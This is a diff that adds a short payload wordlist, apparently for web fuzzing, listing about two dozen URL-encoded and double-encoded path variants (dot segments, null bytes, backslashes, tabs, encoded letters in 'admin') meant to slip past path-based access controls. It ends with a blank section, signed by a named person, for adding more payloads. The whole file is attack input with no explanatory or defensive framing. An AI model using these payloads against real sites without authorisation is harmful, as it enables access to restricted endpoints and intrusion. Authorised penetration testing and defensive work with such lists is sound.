@@ -1,0 +1,32 @@
+﻿===========================================================
+CORE PAYLOADS
+===========================================================
+/%2e/{path}
+/%252e/{path}
+/%2e%2e/{path}
+/%252e%252e/{path}
+/{path}%2f
+/{path}%252f
+/{path}%5c
+/{path}%255c
+/{path}%00
+/{path}%2500
+/{path}%20
+/{path}%2520
+/{path}%09
+/{path}%2509
+/{path}%2e
+/{path}%252e
+/%61dmin
+/%41dmin
+/%2f{path}
+/%252f{path}
+/%2e%2f{path}
+/%252e%252f{path}
+
+===========================================================
+CUSTOM APPEND SECTION - HIMANSHU
+===========================================================
+# Add your own payloads below
+# Keep same format
+# One payload per line
